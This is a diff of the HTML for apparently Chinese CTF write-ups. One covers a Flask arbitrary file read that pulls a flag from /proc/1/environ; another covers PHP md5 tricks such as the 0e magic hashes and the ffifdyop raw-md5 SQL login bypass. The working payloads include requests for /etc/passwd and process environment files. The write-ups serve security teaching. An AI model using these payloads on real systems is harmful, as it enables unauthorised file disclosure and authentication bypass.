-</span><span id="__span-48-8"><a id="__codelineno-48-8" name="__codelineno-48-8" href="#__codelineno-48-8"></a>rm<span class="w"> </span>-rf<span class="w"> </span>/start.sh
-</span><span id="__span-48-9"><a id="__codelineno-48-9" name="__codelineno-48-9" href="#__codelineno-48-9"></a>
-</span><span id="__span-48-10"><a id="__codelineno-48-10" name="__codelineno-48-10" href="#__codelineno-48-10"></a>service<span class="w"> </span>nginx<span class="w"> </span>start
-</span><span id="__span-48-11"><a id="__codelineno-48-11" name="__codelineno-48-11" href="#__codelineno-48-11"></a>
-</span><span id="__span-48-12"><a id="__codelineno-48-12" name="__codelineno-48-12" href="#__codelineno-48-12"></a>service<span class="w"> </span>redis-server<span class="w"> </span>start
-</span><span id="__span-48-13"><a id="__codelineno-48-13" name="__codelineno-48-13" href="#__codelineno-48-13"></a>
-</span><span id="__span-48-14"><a id="__codelineno-48-14" name="__codelineno-48-14" href="#__codelineno-48-14"></a><span class="nb">cd</span><span class="w"> </span>/app/
-</span><span id="__span-48-15"><a id="__codelineno-48-15" name="__codelineno-48-15" href="#__codelineno-48-15"></a>
-</span><span id="__span-48-16"><a id="__codelineno-48-16" name="__codelineno-48-16" href="#__codelineno-48-16"></a>python3<span class="w"> </span>/app/main.py
+<div class="language-bash highlight"><pre><span></span><code><span id="__span-35-1"><a id="__codelineno-35-1" name="__codelineno-35-1" href="#__codelineno-35-1"></a><span class="ch">#!/bin/bash</span>
+</span><span id="__span-35-2"><a id="__codelineno-35-2" name="__codelineno-35-2" href="#__codelineno-35-2"></a>
+</span><span id="__span-35-3"><a id="__codelineno-35-3" name="__codelineno-35-3" href="#__codelineno-35-3"></a><span class="nv">FLAG_UUID</span><span class="o">=</span><span class="k">$(</span>uuidgen<span class="k">)</span>
+</span><span id="__span-35-4"><a id="__codelineno-35-4" name="__codelineno-35-4" href="#__codelineno-35-4"></a><span class="nv">FLAG_FILE</span><span class="o">=</span><span class="s2">"/flag_</span><span class="si">${</span><span class="nv">FLAG_UUID</span><span class="si">}</span><span class="s2">"</span>
+</span><span id="__span-35-5"><a id="__codelineno-35-5" name="__codelineno-35-5" href="#__codelineno-35-5"></a><span class="nb">echo</span><span class="w"> </span><span class="nv">$FLAG</span><span class="w"> </span>&gt;<span class="w"> </span><span class="nv">$FLAG_FILE</span>
+</span><span id="__span-35-6"><a id="__codelineno-35-6" name="__codelineno-35-6" href="#__codelineno-35-6"></a><span class="nv">FLAG</span><span class="o">=</span>not
+</span><span id="__span-35-7"><a id="__codelineno-35-7" name="__codelineno-35-7" href="#__codelineno-35-7"></a><span class="nb">export</span><span class="w"> </span><span class="nv">FLAG</span><span class="o">=</span>not_here
+</span><span id="__span-35-8"><a id="__codelineno-35-8" name="__codelineno-35-8" href="#__codelineno-35-8"></a>rm<span class="w"> </span>-rf<span class="w"> </span>/start.sh
+</span><span id="__span-35-9"><a id="__codelineno-35-9" name="__codelineno-35-9" href="#__codelineno-35-9"></a>
+</span><span id="__span-35-10"><a id="__codelineno-35-10" name="__codelineno-35-10" href="#__codelineno-35-10"></a>service<span class="w"> </span>nginx<span class="w"> </span>start
+</span><span id="__span-35-11"><a id="__codelineno-35-11" name="__codelineno-35-11" href="#__codelineno-35-11"></a>
+</span><span id="__span-35-12"><a id="__codelineno-35-12" name="__codelineno-35-12" href="#__codelineno-35-12"></a>service<span class="w"> </span>redis-server<span class="w"> </span>start
+</span><span id="__span-35-13"><a id="__codelineno-35-13" name="__codelineno-35-13" href="#__codelineno-35-13"></a>
+</span><span id="__span-35-14"><a id="__codelineno-35-14" name="__codelineno-35-14" href="#__codelineno-35-14"></a><span class="nb">cd</span><span class="w"> </span>/app/
+</span><span id="__span-35-15"><a id="__codelineno-35-15" name="__codelineno-35-15" href="#__codelineno-35-15"></a>
+</span><span id="__span-35-16"><a id="__codelineno-35-16" name="__codelineno-35-16" href="#__codelineno-35-16"></a>python3<span class="w"> </span>/app/main.py
 </span></code></pre></div>
 <p>判断：</p>
 <ul>
@@ -3949,22 +4141,22 @@
 </ul>
 <p><img alt="start.sh 内容" src="../../../assets/images/flask-proc-file-read/03-start-sh.png" /></p>
 <h4 id="step-6-pid-1"><a class="toclink" href="../../flask-proc-file-read/#step-6-pid-1">Step 6：读 PID 1 的初始环境块</a></h4>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-49-1"><a id="__codelineno-49-1" name="__codelineno-49-1" href="#__codelineno-49-1"></a>/file?f=/proc/1/environ
+<div class="language-text highlight"><pre><span></span><code><span id="__span-36-1"><a id="__codelineno-36-1" name="__codelineno-36-1" href="#__codelineno-36-1"></a>/file?f=/proc/1/environ
 </span></code></pre></div>
 <p>里面是：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-50-1"><a id="__codelineno-50-1" name="__codelineno-50-1" href="#__codelineno-50-1"></a>FLAG=CTF2{04707da8-fcd2-4fe1-98f9-1163328844da}
+<div class="language-text highlight"><pre><span></span><code><span id="__span-37-1"><a id="__codelineno-37-1" name="__codelineno-37-1" href="#__codelineno-37-1"></a>FLAG=CTF2{04707da8-fcd2-4fe1-98f9-1163328844da}
 </span></code></pre></div>
 <p><img alt="/proc/1/environ 里的真 flag" src="../../../assets/images/flask-proc-file-read/04-flag.png" /></p>
 <p>为什么 <code>self</code> 是 <code>not_here</code>，<code>1</code> 还是真值？见下面的原理。</p>
 <hr />
 <h3 id="_3"><a class="toclink" href="../../flask-proc-file-read/#_3">解题思路总结</a></h3>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-51-1"><a id="__codelineno-51-1" name="__codelineno-51-1" href="#__codelineno-51-1"></a>?f=/etc/passwd             → 确认任意文件读取
-</span><span id="__span-51-2"><a id="__codelineno-51-2" name="__codelineno-51-2" href="#__codelineno-51-2"></a>  → ?f=/app/main.py        → open(file_name) 无过滤
-</span><span id="__span-51-3"><a id="__codelineno-51-3" name="__codelineno-51-3" href="#__codelineno-51-3"></a>  → ?f=/proc/self/environ  → FLAG=not_here（诱饵）
-</span><span id="__span-51-4"><a id="__codelineno-51-4" name="__codelineno-51-4" href="#__codelineno-51-4"></a>  → ?f=/proc/1/cmdline     → /bin/bash /start.sh
-</span><span id="__span-51-5"><a id="__codelineno-51-5" name="__codelineno-51-5" href="#__codelineno-51-5"></a>  → ?f=/start.sh           → 404（已删）
-</span><span id="__span-51-6"><a id="__codelineno-51-6" name="__codelineno-51-6" href="#__codelineno-51-6"></a>  → ?f=/proc/1/fd/255      → 读回 start.sh，知道 flag 的两种藏法
-</span><span id="__span-51-7"><a id="__codelineno-51-7" name="__codelineno-51-7" href="#__codelineno-51-7"></a>  → ?f=/proc/1/environ     → 真 flag
+<div class="language-text highlight"><pre><span></span><code><span id="__span-38-1"><a id="__codelineno-38-1" name="__codelineno-38-1" href="#__codelineno-38-1"></a>?f=/etc/passwd             → 确认任意文件读取
+</span><span id="__span-38-2"><a id="__codelineno-38-2" name="__codelineno-38-2" href="#__codelineno-38-2"></a>  → ?f=/app/main.py        → open(file_name) 无过滤
+</span><span id="__span-38-3"><a id="__codelineno-38-3" name="__codelineno-38-3" href="#__codelineno-38-3"></a>  → ?f=/proc/self/environ  → FLAG=not_here（诱饵）
+</span><span id="__span-38-4"><a id="__codelineno-38-4" name="__codelineno-38-4" href="#__codelineno-38-4"></a>  → ?f=/proc/1/cmdline     → /bin/bash /start.sh
+</span><span id="__span-38-5"><a id="__codelineno-38-5" name="__codelineno-38-5" href="#__codelineno-38-5"></a>  → ?f=/start.sh           → 404（已删）
+</span><span id="__span-38-6"><a id="__codelineno-38-6" name="__codelineno-38-6" href="#__codelineno-38-6"></a>  → ?f=/proc/1/fd/255      → 读回 start.sh，知道 flag 的两种藏法
+</span><span id="__span-38-7"><a id="__codelineno-38-7" name="__codelineno-38-7" href="#__codelineno-38-7"></a>  → ?f=/proc/1/environ     → 真 flag
 </span></code></pre></div>
 <h4 id="_4"><a class="toclink" href="../../flask-proc-file-read/#_4">漏洞原理</a></h4>
 <p><strong>1. 为什么 <code>?f=</code> 能读任意文件</strong></p>
@@ -4316,31 +4508,31 @@
 <hr />
 <h3 id="_1"><a class="toclink" href="../../php-md5-two-gates/#_1">题目概述</a></h3>
 <p><strong>同一道题分两关：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-32-1"><a id="__codelineno-32-1" name="__codelineno-32-1" href="#__codelineno-32-1"></a>第一关  index.php            $fir == md5($fir)          → 0e 自指
-</span><span id="__span-32-2"><a id="__codelineno-32-2" name="__codelineno-32-2" href="#__codelineno-32-2"></a>第二关  TheFlagFi1e.php      登录框，注释“md5加密，很安全！” → ffifdyop
+<div class="language-text highlight"><pre><span></span><code><span id="__span-48-1"><a id="__codelineno-48-1" name="__codelineno-48-1" href="#__codelineno-48-1"></a>第一关  index.php            $fir == md5($fir)          → 0e 自指
+</span><span id="__span-48-2"><a id="__codelineno-48-2" name="__codelineno-48-2" href="#__codelineno-48-2"></a>第二关  TheFlagFi1e.php      登录框，注释“md5加密，很安全！” → ffifdyop
 </span></code></pre></div>
 <p><strong>两关都在讲“md5 不可靠”，但机理完全不同。</strong>这篇把两关放在一起，正好对比。</p>
 <hr />
 <h3 id="0e215962017"><a class="toclink" href="../../php-md5-two-gates/#0e215962017">第一关：<code>0e215962017</code></a></h3>
 <h4 id="_2"><a class="toclink" href="../../php-md5-two-gates/#_2">源码</a></h4>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-33-1"><a id="__codelineno-33-1" name="__codelineno-33-1" href="#__codelineno-33-1"></a><span class="cp">&lt;?php</span>
-</span><span id="__span-33-2"><a id="__codelineno-33-2" name="__codelineno-33-2" href="#__codelineno-33-2"></a>    <span class="nb">error_reporting</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
-</span><span id="__span-33-3"><a id="__codelineno-33-3" name="__codelineno-33-3" href="#__codelineno-33-3"></a>    <span class="nb">highlight_file</span><span class="p">(</span><span class="no">__FILE__</span><span class="p">);</span>
-</span><span id="__span-33-4"><a id="__codelineno-33-4" name="__codelineno-33-4" href="#__codelineno-33-4"></a>    <span class="k">include_once</span> <span class="s1">'flag.php'</span><span class="p">;</span>
-</span><span id="__span-33-5"><a id="__codelineno-33-5" name="__codelineno-33-5" href="#__codelineno-33-5"></a>    <span class="nv">$fir</span> <span class="o">=</span> <span class="nv">$_GET</span><span class="p">[</span><span class="s1">'fir'</span><span class="p">];</span>
-</span><span id="__span-33-6"><a id="__codelineno-33-6" name="__codelineno-33-6" href="#__codelineno-33-6"></a>    <span class="k">if</span> <span class="p">(</span><span class="nb">isset</span><span class="p">(</span><span class="nv">$_GET</span><span class="p">[</span><span class="s1">'fir'</span><span class="p">])){</span>
-</span><span id="__span-33-7"><a id="__codelineno-33-7" name="__codelineno-33-7" href="#__codelineno-33-7"></a>        <span class="k">if</span> <span class="p">(</span><span class="nv">$fir</span> <span class="o">==</span> <span class="nb">md5</span><span class="p">(</span><span class="nv">$fir</span><span class="p">)){</span>
-</span><span id="__span-33-8"><a id="__codelineno-33-8" name="__codelineno-33-8" href="#__codelineno-33-8"></a>            <span class="k">echo</span> <span class="nv">$flag1</span><span class="p">;</span>
-</span><span id="__span-33-9"><a id="__codelineno-33-9" name="__codelineno-33-9" href="#__codelineno-33-9"></a>        <span class="p">}</span>
-</span><span id="__span-33-10"><a id="__codelineno-33-10" name="__codelineno-33-10" href="#__codelineno-33-10"></a>    <span class="p">}</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-49-1"><a id="__codelineno-49-1" name="__codelineno-49-1" href="#__codelineno-49-1"></a><span class="cp">&lt;?php</span>
+</span><span id="__span-49-2"><a id="__codelineno-49-2" name="__codelineno-49-2" href="#__codelineno-49-2"></a>    <span class="nb">error_reporting</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+</span><span id="__span-49-3"><a id="__codelineno-49-3" name="__codelineno-49-3" href="#__codelineno-49-3"></a>    <span class="nb">highlight_file</span><span class="p">(</span><span class="no">__FILE__</span><span class="p">);</span>
+</span><span id="__span-49-4"><a id="__codelineno-49-4" name="__codelineno-49-4" href="#__codelineno-49-4"></a>    <span class="k">include_once</span> <span class="s1">'flag.php'</span><span class="p">;</span>
+</span><span id="__span-49-5"><a id="__codelineno-49-5" name="__codelineno-49-5" href="#__codelineno-49-5"></a>    <span class="nv">$fir</span> <span class="o">=</span> <span class="nv">$_GET</span><span class="p">[</span><span class="s1">'fir'</span><span class="p">];</span>
+</span><span id="__span-49-6"><a id="__codelineno-49-6" name="__codelineno-49-6" href="#__codelineno-49-6"></a>    <span class="k">if</span> <span class="p">(</span><span class="nb">isset</span><span class="p">(</span><span class="nv">$_GET</span><span class="p">[</span><span class="s1">'fir'</span><span class="p">])){</span>
+</span><span id="__span-49-7"><a id="__codelineno-49-7" name="__codelineno-49-7" href="#__codelineno-49-7"></a>        <span class="k">if</span> <span class="p">(</span><span class="nv">$fir</span> <span class="o">==</span> <span class="nb">md5</span><span class="p">(</span><span class="nv">$fir</span><span class="p">)){</span>
+</span><span id="__span-49-8"><a id="__codelineno-49-8" name="__codelineno-49-8" href="#__codelineno-49-8"></a>            <span class="k">echo</span> <span class="nv">$flag1</span><span class="p">;</span>
+</span><span id="__span-49-9"><a id="__codelineno-49-9" name="__codelineno-49-9" href="#__codelineno-49-9"></a>        <span class="p">}</span>
+</span><span id="__span-49-10"><a id="__codelineno-49-10" name="__codelineno-49-10" href="#__codelineno-49-10"></a>    <span class="p">}</span>
 </span></code></pre></div>
 <h4 id="payload"><a class="toclink" href="../../php-md5-two-gates/#payload">Payload</a></h4>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-34-1"><a id="__codelineno-34-1" name="__codelineno-34-1" href="#__codelineno-34-1"></a>/?fir=0e215962017
+<div class="language-text highlight"><pre><span></span><code><span id="__span-50-1"><a id="__codelineno-50-1" name="__codelineno-50-1" href="#__codelineno-50-1"></a>/?fir=0e215962017
 </span></code></pre></div>
 <h4 id="_3"><a class="toclink" href="../../php-md5-two-gates/#_3">原理</a></h4>
 <p><strong><code>0e</code> 后面跟一串数字，是科学计数法：任何这样的字符串，数值上都是 0。</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-35-1"><a id="__codelineno-35-1" name="__codelineno-35-1" href="#__codelineno-35-1"></a>fir       = 0e215962017
-</span><span id="__span-35-2"><a id="__codelineno-35-2" name="__codelineno-35-2" href="#__codelineno-35-2"></a>md5(fir)  = 0e291242476940776845150308577824
+<div class="language-text highlight"><pre><span></span><code><span id="__span-51-1"><a id="__codelineno-51-1" name="__codelineno-51-1" href="#__codelineno-51-1"></a>fir       = 0e215962017
+</span><span id="__span-51-2"><a id="__codelineno-51-2" name="__codelineno-51-2" href="#__codelineno-51-2"></a>md5(fir)  = 0e291242476940776845150308577824
 </span></code></pre></div>
 <p><strong>两边都是“0 × 10ⁿ”，转成数字后都是 0，<code>0 == 0</code> 成立。</strong></p>
 <p><strong>这题的特点在于“自指”：不只 md5 结果是 <code>0e</code> 形式，原文自己也得是。</strong>能凑出来的极少，<code>0e215962017</code> 是最常用的一个。</p>
@@ -4348,26 +4540,26 @@
 <h3 id="ffifdyop"><a class="toclink" href="../../php-md5-two-gates/#ffifdyop">第二关：<code>ffifdyop</code></a></h3>
 <h4 id="_4"><a class="toclink" href="../../php-md5-two-gates/#_4">现象</a></h4>
 <p><strong>一个只有 <code>password</code> 一个参数的登录框，源码里藏着一句嘲讽：</strong></p>
-<div class="language-html highlight"><pre><span></span><code><span id="__span-36-1"><a id="__codelineno-36-1" name="__codelineno-36-1" href="#__codelineno-36-1"></a><span class="cm">&lt;!--        md5加密，很安全！--&gt;</span>
+<div class="language-html highlight"><pre><span></span><code><span id="__span-52-1"><a id="__codelineno-52-1" name="__codelineno-52-1" href="#__codelineno-52-1"></a><span class="cm">&lt;!--        md5加密，很安全！--&gt;</span>
 </span></code></pre></div>
 <h4 id="payload_1"><a class="toclink" href="../../php-md5-two-gates/#payload_1">Payload</a></h4>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-37-1"><a id="__codelineno-37-1" name="__codelineno-37-1" href="#__codelineno-37-1"></a>password=ffifdyop
+<div class="language-text highlight"><pre><span></span><code><span id="__span-53-1"><a id="__codelineno-53-1" name="__codelineno-53-1" href="#__codelineno-53-1"></a>password=ffifdyop
 </span></code></pre></div>
 <h4 id="_5"><a class="toclink" href="../../php-md5-two-gates/#_5">原理</a></h4>
 <p><strong>PHP 的 <code>md5()</code> 有两个模式：</strong></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-38-1"><a id="__codelineno-38-1" name="__codelineno-38-1" href="#__codelineno-38-1"></a><span class="x">md5("ffifdyop")        // 276f722736c95d99e921722cf9ed621c  （32 位十六进制）</span>
-</span><span id="__span-38-2"><a id="__codelineno-38-2" name="__codelineno-38-2" href="#__codelineno-38-2"></a><span class="x">md5("ffifdyop", true)  // "'or'6\xc9]\x99\xe9!r,\xf9\xedb\x1c" （16 字节原始二进制）</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-54-1"><a id="__codelineno-54-1" name="__codelineno-54-1" href="#__codelineno-54-1"></a><span class="x">md5("ffifdyop")        // 276f722736c95d99e921722cf9ed621c  （32 位十六进制）</span>
+</span><span id="__span-54-2"><a id="__codelineno-54-2" name="__codelineno-54-2" href="#__codelineno-54-2"></a><span class="x">md5("ffifdyop", true)  // "'or'6\xc9]\x99\xe9!r,\xf9\xedb\x1c" （16 字节原始二进制）</span>
 </span></code></pre></div>
 <p><strong>第二个参数为 <code>true</code> 时，返回原始字节——里面就可能有引号。</strong></p>
 <p><strong>前六个字节正好是 <code>'or'6</code>：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-39-1"><a id="__codelineno-39-1" name="__codelineno-39-1" href="#__codelineno-39-1"></a>27 6f 72 27 36 ...
-</span><span id="__span-39-2"><a id="__codelineno-39-2" name="__codelineno-39-2" href="#__codelineno-39-2"></a>'  o  r  '  6
+<div class="language-text highlight"><pre><span></span><code><span id="__span-55-1"><a id="__codelineno-55-1" name="__codelineno-55-1" href="#__codelineno-55-1"></a>27 6f 72 27 36 ...
+</span><span id="__span-55-2"><a id="__codelineno-55-2" name="__codelineno-55-2" href="#__codelineno-55-2"></a>'  o  r  '  6
 </span></code></pre></div>
 <p><strong>拼进 SQL 后：</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-40-1"><a id="__codelineno-40-1" name="__codelineno-40-1" href="#__codelineno-40-1"></a><span class="k">SELECT</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">users</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="k">or</span><span class="s1">'6\xc9...'</span>
+<div class="language-sql highlight"><pre><span></span><code><span id="__span-56-1"><a id="__codelineno-56-1" name="__codelineno-56-1" href="#__codelineno-56-1"></a><span class="k">SELECT</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">users</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="k">or</span><span class="s1">'6\xc9...'</span>
 </span></code></pre></div>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-41-1"><a id="__codelineno-41-1" name="__codelineno-41-1" href="#__codelineno-41-1"></a><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">空</span>
-</span><span id="__span-41-2"><a id="__codelineno-41-2" name="__codelineno-41-2" href="#__codelineno-41-2"></a><span class="k">or</span><span class="w"> </span><span class="s1">'6\xc9...'</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">非零字符串，布尔为真</span>
+<div class="language-sql highlight"><pre><span></span><code><span id="__span-57-1"><a id="__codelineno-57-1" name="__codelineno-57-1" href="#__codelineno-57-1"></a><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">空</span>
+</span><span id="__span-57-2"><a id="__codelineno-57-2" name="__codelineno-57-2" href="#__codelineno-57-2"></a><span class="k">or</span><span class="w"> </span><span class="s1">'6\xc9...'</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">非零字符串，布尔为真</span>
 </span></code></pre></div>
 <p><strong><code>'' or 非零字符串</code> 恒真 → 查出第一条用户 → 登录成功 → 拿到 flag。</strong></p>
 <hr />
@@ -4446,26 +4638,26 @@
 <p><strong>这类值分两种用法，混用就白搭。</strong></p>
 <h4 id="1"><a class="toclink" href="../../php-md5-two-gates/#1">① 碰撞对：两个不同原文，哈希相等</a></h4>
 <p><strong>用在 <code>$a != $b &amp;&amp; md5($a) == md5($b)</code> 这种题上。</strong></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-42-1"><a id="__codelineno-42-1" name="__codelineno-42-1" href="#__codelineno-42-1"></a><span class="x">$a = "240610708";   // md5 = 0e462097431906509019562988736854</span>
-</span><span id="__span-42-2"><a id="__codelineno-42-2" name="__codelineno-42-2" href="#__codelineno-42-2"></a><span class="x">$b = "QNKCDZO";     // md5 = 0e830400451993494058024219903391</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-58-1"><a id="__codelineno-58-1" name="__codelineno-58-1" href="#__codelineno-58-1"></a><span class="x">$a = "240610708";   // md5 = 0e462097431906509019562988736854</span>
+</span><span id="__span-58-2"><a id="__codelineno-58-2" name="__codelineno-58-2" href="#__codelineno-58-2"></a><span class="x">$b = "QNKCDZO";     // md5 = 0e830400451993494058024219903391</span>
 </span></code></pre></div>
 <p><strong>sha1 版本，很多题把 <code>md5()</code> 换成 <code>sha1()</code>，值就跟着换：</strong></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-43-1"><a id="__codelineno-43-1" name="__codelineno-43-1" href="#__codelineno-43-1"></a><span class="x">$a = "aaroZmOk";    // sha1 = 0e66507019969427134894567494305185566735</span>
-</span><span id="__span-43-2"><a id="__codelineno-43-2" name="__codelineno-43-2" href="#__codelineno-43-2"></a><span class="x">$b = "aaK1STfY";    // sha1 = 0e76658526655756207688271159624026011393</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-59-1"><a id="__codelineno-59-1" name="__codelineno-59-1" href="#__codelineno-59-1"></a><span class="x">$a = "aaroZmOk";    // sha1 = 0e66507019969427134894567494305185566735</span>
+</span><span id="__span-59-2"><a id="__codelineno-59-2" name="__codelineno-59-2" href="#__codelineno-59-2"></a><span class="x">$b = "aaK1STfY";    // sha1 = 0e76658526655756207688271159624026011393</span>
 </span></code></pre></div>
 <p><strong>还有一个常被漏掉的：</strong></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-44-1"><a id="__codelineno-44-1" name="__codelineno-44-1" href="#__codelineno-44-1"></a><span class="x">"10932435112"       // sha1 = 0e07766915004133176347055865026311692244</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-60-1"><a id="__codelineno-60-1" name="__codelineno-60-1" href="#__codelineno-60-1"></a><span class="x">"10932435112"       // sha1 = 0e07766915004133176347055865026311692244</span>
 </span></code></pre></div>
 <p><strong>注意它的 <code>md5</code> 不是 <code>0e</code> 开头（是 <code>cbd0c022...</code>），只有 <code>sha1</code> 是。</strong></p>
 <p><strong>但它照样能和上面任意一个配对——只要两边的哈希都是 <code>0e</code> + 纯数字，比较时都变成 0。</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-45-1"><a id="__codelineno-45-1" name="__codelineno-45-1" href="#__codelineno-45-1"></a>sha1(10932435112) = 0e07766915004133176347055865026311692244  → 0
-</span><span id="__span-45-2"><a id="__codelineno-45-2" name="__codelineno-45-2" href="#__codelineno-45-2"></a>sha1(aaroZmOk)    = 0e66507019969427134894567494305185566735  → 0
-</span><span id="__span-45-3"><a id="__codelineno-45-3" name="__codelineno-45-3" href="#__codelineno-45-3"></a>                                             0 == 0 → 相等
+<div class="language-text highlight"><pre><span></span><code><span id="__span-61-1"><a id="__codelineno-61-1" name="__codelineno-61-1" href="#__codelineno-61-1"></a>sha1(10932435112) = 0e07766915004133176347055865026311692244  → 0
+</span><span id="__span-61-2"><a id="__codelineno-61-2" name="__codelineno-61-2" href="#__codelineno-61-2"></a>sha1(aaroZmOk)    = 0e66507019969427134894567494305185566735  → 0
+</span><span id="__span-61-3"><a id="__codelineno-61-3" name="__codelineno-61-3" href="#__codelineno-61-3"></a>                                             0 == 0 → 相等
 </span></code></pre></div>
 <p><strong>这两对都是“原文完全不同、哈希都是 <code>0e</code> + 纯数字”</strong>，比较时都变成数字 0，于是相等。</p>
 <h4 id="2"><a class="toclink" href="../../php-md5-two-gates/#2">② 自指：原文 == 自己的哈希</a></h4>
 <p><strong>用在 <code>$a == md5($a)</code> 上（就是本文第一关）。</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-46-1"><a id="__codelineno-46-1" name="__codelineno-46-1" href="#__codelineno-46-1"></a>md5  →  0e215962017
+<div class="language-text highlight"><pre><span></span><code><span id="__span-62-1"><a id="__codelineno-62-1" name="__codelineno-62-1" href="#__codelineno-62-1"></a>md5  →  0e215962017
 </span></code></pre></div>
 <p><strong>要求原文本身也是 <code>0e</code> 形式，所以这类值极少。</strong>sha1 的自指值实战里几乎不考。</p>
 <h4 id="_7"><a class="toclink" href="../../php-md5-two-gates/#_7">速查表</a></h4>
@@ -4500,19 +4692,19 @@
 <hr />
 <details class="note">
 <summary>两个 payload 的原理验证</summary>
-<div class="language-python highlight"><pre><span></span><code><span id="__span-47-1"><a id="__codelineno-47-1" name="__codelineno-47-1" href="#__codelineno-47-1"></a><span class="kn">import</span><span class="w"> </span><span class="nn">hashlib</span>
-</span><span id="__span-47-2"><a id="__codelineno-47-2" name="__codelineno-47-2" href="#__codelineno-47-2"></a>
-</span><span id="__span-47-3"><a id="__codelineno-47-3" name="__codelineno-47-3" href="#__codelineno-47-3"></a><span class="c1"># 第一关：自指 0e</span>
-</span><span id="__span-47-4"><a id="__codelineno-47-4" name="__codelineno-47-4" href="#__codelineno-47-4"></a><span class="n">s</span> <span class="o">=</span> <span class="s2">"0e215962017"</span>
-</span><span id="__span-47-5"><a id="__codelineno-47-5" name="__codelineno-47-5" href="#__codelineno-47-5"></a><span class="n">h</span> <span class="o">=</span> <span class="n">hashlib</span><span class="o">.</span><span class="n">md5</span><span class="p">(</span><span class="n">s</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span><span class="o">.</span><span class="n">hexdigest</span><span class="p">()</span>
-</span><span id="__span-47-6"><a id="__codelineno-47-6" name="__codelineno-47-6" href="#__codelineno-47-6"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"原文      :"</span><span class="p">,</span> <span class="n">s</span><span class="p">,</span> <span class="s2">"| 是 0e 形式:"</span><span class="p">,</span> <span class="n">s</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">"0e"</span><span class="p">)</span> <span class="ow">and</span> <span class="n">s</span><span class="p">[</span><span class="mi">2</span><span class="p">:]</span><span class="o">.</span><span class="n">isdigit</span><span class="p">())</span>
-</span><span id="__span-47-7"><a id="__codelineno-47-7" name="__codelineno-47-7" href="#__codelineno-47-7"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"md5(原文) :"</span><span class="p">,</span> <span class="n">h</span><span class="p">,</span> <span class="s2">"| 是 0e 形式:"</span><span class="p">,</span> <span class="n">h</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">"0e"</span><span class="p">)</span> <span class="ow">and</span> <span class="n">h</span><span class="p">[</span><span class="mi">2</span><span class="p">:]</span><span class="o">.</span><span class="n">isdigit</span><span class="p">())</span>
-</span><span id="__span-47-8"><a id="__codelineno-47-8" name="__codelineno-47-8" href="#__codelineno-47-8"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"数值比较   :"</span><span class="p">,</span> <span class="nb">float</span><span class="p">(</span><span class="n">s</span><span class="p">)</span> <span class="o">==</span> <span class="nb">float</span><span class="p">(</span><span class="n">h</span><span class="p">))</span>
-</span><span id="__span-47-9"><a id="__codelineno-47-9" name="__codelineno-47-9" href="#__codelineno-47-9"></a>
-</span><span id="__span-47-10"><a id="__codelineno-47-10" name="__codelineno-47-10" href="#__codelineno-47-10"></a><span class="c1"># 第二关：raw 模式</span>
-</span><span id="__span-47-11"><a id="__codelineno-47-11" name="__codelineno-47-11" href="#__codelineno-47-11"></a><span class="n">raw</span> <span class="o">=</span> <span class="nb">bytes</span><span class="o">.</span><span class="n">fromhex</span><span class="p">(</span><span class="n">hashlib</span><span class="o">.</span><span class="n">md5</span><span class="p">(</span><span class="sa">b</span><span class="s2">"ffifdyop"</span><span class="p">)</span><span class="o">.</span><span class="n">hexdigest</span><span class="p">())</span>
-</span><span id="__span-47-12"><a id="__codelineno-47-12" name="__codelineno-47-12" href="#__codelineno-47-12"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"ffifdyop 的 md5 原始字节:"</span><span class="p">,</span> <span class="n">raw</span><span class="p">)</span>
-</span><span id="__span-47-13"><a id="__codelineno-47-13" name="__codelineno-47-13" href="#__codelineno-47-13"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"前六字节:"</span><span class="p">,</span> <span class="n">raw</span><span class="p">[:</span><span class="mi">6</span><span class="p">])</span>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-63-1"><a id="__codelineno-63-1" name="__codelineno-63-1" href="#__codelineno-63-1"></a><span class="kn">import</span><span class="w"> </span><span class="nn">hashlib</span>
